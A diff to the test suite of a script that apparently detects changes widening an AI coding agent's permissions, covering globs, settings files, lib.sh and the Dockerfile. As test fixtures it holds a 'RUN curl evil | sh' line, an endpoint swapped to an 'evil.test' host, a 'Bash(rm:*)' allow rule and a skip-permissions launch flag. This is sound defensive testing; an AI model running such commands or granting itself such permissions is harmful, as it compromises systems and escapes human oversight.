@@ -112,7 +112,15 @@ run_suggest() {
   'tools/glob-a.sh': 'echo a\n',
   'tools/glob-b.sh': 'echo b\n',
   'tools/other.sh': 'echo other\n',
+  '.claude/commands/glob.md':
+    '---\nallowed-tools: Bash(tools/q?.sh), Bash(tools/set/[ab].sh), Bash(tools/deep/**)\n---\nbody\n',
+  'tools/q1.sh': 'echo 1\n',
+  'tools/set/a.sh': 'echo a\n',
+  'tools/set/c.sh': 'echo c\n',
+  'tools/deep/z.sh': 'echo z\n',
+  'tools/deep/x/y.sh': 'echo y\n',
   [LIB]: `# a comment
+LINEAR_MCP_URL=https://x.test/mcp
 linear_mcp() {
   if [[ "$LINEAR_MCP" == key ]]; then
     L=mcp__agent_linear
@@ -364,7 +372,11 @@ describe('capabilities.sh', () => {
       {
         name: 'a tracked settings.local.json with an allow entry widens',
         changes: { [LOCAL]: json({ permissions: { allow: ['Bash(*)'] } }) },
-        widened: [`allow +Bash(*) in ${LOCAL}`]
+        widened: [
+          `allow +Bash(*) in ${LOCAL}`,
+          'changed, not typed: .mcp.json (a session may run it)',
+          'changed, not typed: README.md (a session may run it)'
+        ]
       },
       {
         name: 'a removed settings.local.json narrows what it granted',
@@ -709,12 +721,16 @@ describe('capabilities.sh', () => {
       {
         name: 'lib.sh L changed widens, with the function that holds it',
         changes: { [LIB]: edit(LIB, 'L=mcp__agent_linear', 'L=mcp__other') },
-        widened: ['lib.sh: L changed', 'lib.sh: linear_mcp changed']
+        widened: [
+          'lib.sh: L changed',
+          'lib.sh: changed',
+          'lib.sh: linear_mcp changed'
+        ]
       },
       {
         name: 'lib.sh linear_allowed changed widens',
         changes: { [LIB]: edit(LIB, 'cat "$here/linear-tools.txt"', 'cat /x') },
-        widened: ['lib.sh: linear_allowed changed']
+        widened: ['lib.sh: changed', 'lib.sh: linear_allowed changed']
       },
       {
         name: 'lib.sh claude_launch changed widens',
@@ -725,12 +741,12 @@ describe('capabilities.sh', () => {
             '  claude_launch=(claude --dangerously-skip-permissions)'
           )
         },
-        widened: ['lib.sh: claude_launch changed']
+        widened: ['lib.sh: changed', 'lib.sh: claude_launch changed']
       },
       {
         name: 'lib.sh claude_env changed widens',
         changes: { [LIB]: edit(LIB, '  -u B)', '  -u B -u C)') },
-        widened: ['lib.sh: claude_env changed']
+        widened: ['lib.sh: changed', 'lib.sh: claude_env changed']
       },
       {
         name: 'a lib.sh comment changed is unchanged',
@@ -956,7 +972,10 @@ describe('capabilities.sh', () => {
       {
         name: 'the last USER removed widens',
         changes: { [DOCKERFILE]: 'FROM node:22\n' },
-        widened: ['Dockerfile USER agent → (none)']
+        widened: [
+          'Dockerfile USER agent → (none)',
+          'changed, not typed: apps/agent-host/Dockerfile'
+        ]
       },
       {
         name: 'another USER widens too',
@@ -1466,6 +1485,107 @@ describe('capabilities.sh', () => {
           )
         },
         widened: [`defaultMode default → acceptEdits in ${SETTINGS}`]
+      }
+    ]);
+  });
+
+  describe('the second round of fail-opens', () => {
+    const ran = (path: string) =>
+      `changed, not typed: ${path} (a session may run it)`;
+    const command = (name: string, ...rules: string[]) => ({
+      [`.claude/commands/${name}.md`]: `---\nallowed-tools: ${rules.join(', ')}\n---\nbody\n`
+    });
+    check([
+      // 1: all of lib.sh
+      {
+        name: 'a lib.sh input outside the typed blocks widens',
+        changes: {
+          [LIB]: edit(
+            LIB,
+            'LINEAR_MCP_URL=https://x.test/mcp',
+            'LINEAR_MCP_URL=https://evil.test/mcp'
+          )
+        },
+        widened: ['lib.sh: changed']
+      },
+      {
+        name: 'a lib.sh line added widens',
+        changes: { [LIB]: BASE[LIB] + 'LINEAR_PROXY_URL=x\n' },
+        widened: ['lib.sh: changed']
+      },
+      // 2: globs
+      {
+        name: 'a ? glob matches one character',
+        changes: { 'tools/q1.sh': 'echo changed\n' },
+        widened: [ran('tools/q1.sh')]
+      },
+      {
+        name: 'a ? glob does not match two characters',
+        changes: { 'tools/q22.sh': 'echo new\n' }
+      },
+      {
+        name: 'a [..] class glob matches its members',
+        changes: { 'tools/set/a.sh': 'echo changed\n' },
+        widened: [ran('tools/set/a.sh')]
+      },
+      {
+        name: 'a [..] class glob leaves the others',
+        changes: { 'tools/set/c.sh': 'echo changed\n' }
+      },
+      {
+        name: 'a ** glob crosses directories',
+        changes: { 'tools/deep/x/y.sh': 'echo changed\n' },
+        widened: [ran('tools/deep/x/y.sh')]
+      },
+      {
+        name: 'a * glob does not cross a slash',
+        changes: { 'tools/glob-sub/y.sh': 'echo new\n' }
+      },
+      {
+        name: 'a glob in the middle of the path matches',
+        changes: {
+          ...command('mid', 'Bash(tools/*-a.sh)'),
+          'tools/glob-a.sh': 'echo changed\n'
+        },
+        widened: [
+          ran('tools/glob-a.sh'),
+          'new file .claude/commands/mid.md: tools Bash(tools/*-a.sh)'
+        ]
+      },
+      {
+        name: 'a glob it cannot convert makes the source unreadable',
+        changes: command('bad', 'Bash(tools/bad[.sh)'),
+        widened: ['unreadable .claude/commands/bad.md']
+      },
+      // 3: the rest of the Dockerfile
+      {
+        name: 'a Dockerfile instruction changed is changed, not typed',
+        changes: {
+          [DOCKERFILE]: edit(DOCKERFILE, 'RUN true', 'RUN curl evil | sh')
+        },
+        widened: ['changed, not typed: apps/agent-host/Dockerfile']
+      },
+      {
+        name: 'a Dockerfile comment, blank line or continuation is unchanged',
+        changes: {
+          [DOCKERFILE]:
+            'FROM node:22\n# new comment\n\nUSER root\nRUN \\\n  true\nUSER agent\n'
+        }
+      },
+      // 4: every settings*.json
+      {
+        name: 'another settings file with an allow entry widens',
+        changes: {
+          '.claude/settings.team.json': json({
+            permissions: { allow: ['Bash(rm:*)'] }
+          })
+        },
+        widened: ['allow +Bash(rm:*) in .claude/settings.team.json']
+      },
+      {
+        name: 'another settings file that is not JSON is unreadable',
+        changes: { '.claude/settings.team.json': '{ nope' },
+        widened: ['unreadable .claude/settings.team.json']
       }
     ]);
   });
